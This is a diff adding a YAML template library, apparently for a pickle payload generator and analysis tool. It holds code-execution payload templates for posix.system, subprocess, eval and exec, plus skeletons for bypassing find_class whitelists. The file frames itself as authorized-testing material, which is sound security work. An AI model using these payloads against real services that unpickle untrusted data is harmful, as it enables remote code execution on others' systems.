@@ -1,0 +1,175 @@
+format: pickle
+format_version: "0"
+templates:
+  - id: pickle-reduce-posix-system
+    name: REDUCE → posix.system
+    category: full
+    framework: Python 标准库（POSIX）
+    version: "Python 2/3；协议 0–5 均可，协议 0 为文本形式"
+    magic: [REDUCE, GLOBAL]
+    placeholders: ["{CMD}"]
+    refs:
+      - "https://docs.python.org/3/library/pickle.html#pickle-opcodes"
+    description: >-
+      GLOBAL posix.system 取得可调用对象，参数元组与 REDUCE 直接调用。最经典 pickle 代码执行路径；
+      目标须允许 posix 模块且未做 find_class 白名单。
+    notes: REDUCE 直接调用，不依赖目标对象的 __reduce__。仅用于授权测试。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "posix.system"
+        format_specific:
+          mode: reduce
+          protocol: 0
+          callable_module: "posix"
+          callable_name: "system"
+          args: ["{CMD}"]
+          state: null
+
+  - id: pickle-reduce-subprocess-check-output
+    name: REDUCE → subprocess.check_output
+    category: full
+    framework: Python 标准库
+    version: "Python 3；任意协议"
+    magic: [REDUCE, GLOBAL]
+    placeholders: ["{CMD}"]
+    refs:
+      - "https://docs.python.org/3/library/subprocess.html#subprocess.check_output"
+    description: >-
+      GLOBAL subprocess.check_output + 参数元组 + REDUCE。参数为单元素列表，例如 ["{CMD}"]；
+      本工具不会执行，只做 pickletools 反汇编。
+    notes: 目标环境需存在 subprocess 模块且允许该全局对象。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "subprocess.check_output"
+        format_specific:
+          mode: reduce
+          protocol: 0
+          callable_module: "subprocess"
+          callable_name: "check_output"
+          args:
+            - ["{CMD}"]
+          state: null
+
+  - id: pickle-reduce-builtins-eval
+    name: REDUCE → builtins.eval
+    category: full
+    framework: Python 标准库
+    version: "Python 3（Python 2 为 __builtin__.eval）"
+    magic: [REDUCE, GLOBAL]
+    placeholders: ["{PYCODE}"]
+    refs:
+      - "https://docs.python.org/3/library/functions.html#eval"
+    description: GLOBAL builtins.eval + 表达式字符串 + REDUCE；用 {PYCODE} 替换为待验证的表达式。
+    notes: Python 2 目标需将模块改为 __builtin__。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "builtins.eval"
+        format_specific:
+          mode: reduce
+          protocol: 0
+          callable_module: "builtins"
+          callable_name: "eval"
+          args: ["{PYCODE}"]
+          state: null
+
+  - id: pickle-reduce-builtins-exec
+    name: REDUCE → builtins.exec
+    category: full
+    framework: Python 标准库
+    version: "Python 3（Python 2 为 __builtin__.exec）"
+    magic: [REDUCE, GLOBAL]
+    placeholders: ["{PYCODE}"]
+    refs:
+      - "https://docs.python.org/3/library/functions.html#exec"
+    description: GLOBAL builtins.exec + 代码字符串 + REDUCE。
+    notes: exec 需要全局/局部命名空间参数时可填 state 或改用 opcode 模式；本模板为最简形式。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "builtins.exec"
+        format_specific:
+          mode: reduce
+          protocol: 0
+          callable_module: "builtins"
+          callable_name: "exec"
+          args: ["{PYCODE}"]
+          state: null
+
+  - id: pickle-getattr-indirect
+    name: getattr 间接构造（绕过研究）
+    category: skeleton
+    framework: Python 标准库
+    version: "协议 2+ 更利于组合；此模板仅展示 getattr 调用"
+    magic: [REDUCE, GLOBAL]
+    placeholders: ["{OBJ}", "{ATTR}"]
+    refs:
+      - "https://docs.python.org/3/library/functions.html#getattr"
+    description: >-
+      GLOBAL builtins.getattr + (obj, name) 只返回属性，并不会自动调用它。研究绕过时通常需要再把返回值与
+      参数元组 REDUCE（或通过 __setstate__/其他白名单对象）组合；本骨架不自动完成该组合。
+    notes: 白名单若只放行 getattr 而禁止 os.system，是否能进一步调用取决于可用对象，需自行验证。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "builtins.getattr"
+        format_specific:
+          mode: reduce
+          protocol: 2
+          callable_module: "builtins"
+          callable_name: "getattr"
+          args: ["{OBJ}", "{ATTR}"]
+          state: null
+
+  - id: pickle-setstate-custom-class
+    name: __setstate__ 自定义类触发
+    category: skeleton
+    framework: 应用自定义类
+    version: "任意协议；协议 0 为文本，示例使用协议 2"
+    magic: [REDUCE, BUILD, __setstate__]
+    placeholders: ["{VALUE}"]
+    refs:
+      - "https://docs.python.org/3/pickle.html#object.__setstate__"
+    description: >-
+      以 demo.gadget.Stateful 作为占位类：GLOBAL/STACK_GLOBAL 取类 → 空参数实例化（REDUCE）→
+      状态字典 → BUILD，若类实现 __setstate__ 则触发。请把类名、模块、state 改成目标应用中的真实成员。
+    notes: demo.gadget.Stateful 是教学占位符，不是真实类；目标环境需存在对应类。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "demo.gadget.Stateful"
+        format_specific:
+          mode: reduce
+          protocol: 2
+          callable_module: "demo.gadget"
+          callable_name: "Stateful"
+          args: []
+          state:
+            key: "{VALUE}"
+
+  - id: pickle-copyreg-reconstructor
+    name: copyreg._reconstructor 构造链
+    category: skeleton
+    framework: Python 标准库 copyreg
+    version: "Python 3（Python 2 为 copy_reg）"
+    magic: [REDUCE, __setstate__]
+    placeholders: ["{CLASS}", "{BASE}", "{STATE}"]
+    refs:
+      - "https://docs.python.org/3/library/copyreg.html#copyreg._reconstructor"
+    description: >-
+      copyreg._reconstructor(cls, base, state) 可重建对象；白名单只放行 copyreg 时可能被用作间接组件。
+      这里把参数写成占位字符串，实际使用需要 GLOBAL/对象引用替换，仅作结构提示。
+    notes: 占位字符串不会被解析为类对象；真实绕过需自行构造对象参数。
+    root: obj1
+    blocks:
+      - id: obj1
+        class: "copyreg._reconstructor"
+        format_specific:
+          mode: reduce
+          protocol: 2
+          callable_module: "copyreg"
+          callable_name: "_reconstructor"
+          args: ["{CLASS}", "{BASE}", "{STATE}"]
+          state: null
